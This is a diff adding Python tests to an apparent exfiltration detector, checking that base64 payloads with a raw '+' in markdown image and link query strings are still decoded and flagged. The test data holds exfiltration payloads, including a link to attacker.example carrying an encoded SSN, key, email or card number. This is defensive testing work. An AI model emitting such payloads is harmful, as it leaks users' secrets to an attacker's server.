@@ -1694,3 +1694,62 @@ def test_an_escape_view_keeps_a_backslash_before_anything_that_is_not_punctuatio
     """
     decision = build("url-exfiltration").check(content, OUT).decision
     assert decision == ("deny" if "attacker" in content else "allow")
+
+
+def _base64_with_a_raw_plus(text: str) -> str:
+    """Standard base64 of `text` and a short tail, holding a `+` left unescaped."""
+    escaped = _base64_with_a_plus(text)
+    return escaped.replace("%2B", "+").replace("%2F", "/").replace("%3D", "=")
+
+
+@pytest.mark.parametrize(
+    ("content", "expected"),
+    [
+        (
+            _IMG.format("?d=" + _base64_with_a_raw_plus("AKIAIOSFODNN7EXAMPLE")),
+            "MARKDOWN_IMAGE_EXFIL",
+        ),
+        (_IMG.format("?d=" + _base64_with_a_raw_plus("ssn 123-45-6789")), "MARKDOWN_IMAGE_EXFIL"),
+        (_IMG.format("?d=" + _base64_with_a_raw_plus("alice@corp.com")), "MARKDOWN_IMAGE_EXFIL"),
+        (_IMG.format("?d=" + _base64_with_a_raw_plus("4111111111111111")), "MARKDOWN_IMAGE_EXFIL"),
+        (
+            "[f](https://attacker.example/f?d=" + _base64_with_a_raw_plus("ssn 123-45-6789") + ")",
+            "LINK_QUERY_PAYLOAD",
+        ),
+    ],
+    ids=["key", "ssn", "address", "card", "ssn-in-a-link"],
+)
+def test_base64_with_a_raw_plus_in_a_query_value_is_decoded(content: str, expected: str) -> None:
+    """A query value is decoded with its `+` as a literal as well as a space.
+
+    Form encoding says a raw `+` in a query is a space, and the server that
+    receives an exfiltrated payload is the attacker's, which reads it however
+    it was written. With `+` read only as a space the base64 run broke in two
+    and decoded to nothing.
+
+    Every case FAILED before the change. Mutation watched: the literal reading
+    left out of the image branch. The four image cases FAIL.
+    """
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [expected]
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        _IMG.format("?d=" + _base64_with_a_raw_plus(PROSE)),
+        _IMG.format("?p=+12125550123"),
+    ],
+    ids=["prose-under-base64-with-a-raw-plus", "telephone-behind-a-raw-plus"],
+)
+def test_the_literal_plus_reading_is_for_the_decoders_only(content: str) -> None:
+    """The prose test, and the data test on the value as written, still see a space.
+
+    A raw `+` in a query means a space, so a telephone number behind one is a
+    space and ten digits, which is no number `pii` reads, and a sentence under
+    base64 is not decoded for the prose test this way. Both are named limits.
+
+    Mutation watched: the literal values handed to the data test as written
+    as well as decoded. The second FAILS. The first passes under it and is here
+    as the statement that the prose test is unchanged.
+    """
+    assert list(build("url-exfiltration").check(content, OUT).findings) == []
